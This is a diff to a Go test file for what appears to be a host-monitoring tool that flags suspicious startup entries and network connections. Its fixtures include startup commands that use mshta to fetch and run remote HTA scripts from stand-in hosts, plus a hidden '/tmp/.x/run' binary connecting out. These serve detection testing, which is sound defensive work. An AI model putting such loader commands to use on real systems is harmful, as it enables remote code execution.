@@ -142,6 +142,32 @@ func TestWatchReplacedFile(t *testing.T) {
 	}
 }
 
+// Somebody said that they know a program, and takes that back.
+func TestForget(t *testing.T) {
+	w, known := newWatcher(t)
+	starts := []Start{{Name: "Loader", Command: "mshta https://203.0.113.24/a.hta", From: "HKCU"}, {Name: "Other", Command: "mshta https://203.0.113.25/b.hta", From: "HKCU"}}
+	online := []Connection{{Program: "/tmp/.x/run", Name: "run", Remote: to("203.0.113.24:443")}}
+	var all []Finding
+	for _, e := range append(w.LookAtStarts(starts, nil), w.LookAtConnections(online)...) {
+		all = append(all, e.Findings...)
+	}
+	if err := known.Add(all...); err != nil {
+		t.Fatal(err)
+	}
+	for _, name := range []string{"Loader", "/tmp/.x/run"} {
+		if err := known.RemoveName(name); err != nil {
+			t.Fatal(err)
+		}
+		w.Forget(name)
+	}
+	if got := told(w.LookAtStarts(starts, nil)); got != "finding Loader" {
+		t.Errorf("got %q", got)
+	}
+	if got := told(w.LookAtConnections(online)); got != "finding run" {
+		t.Errorf("got %q", got)
+	}
+}
+
 func TestWatchConnections(t *testing.T) {
 	w, known := newWatcher(t)
 	talks := func(program string, pid int) Connection {
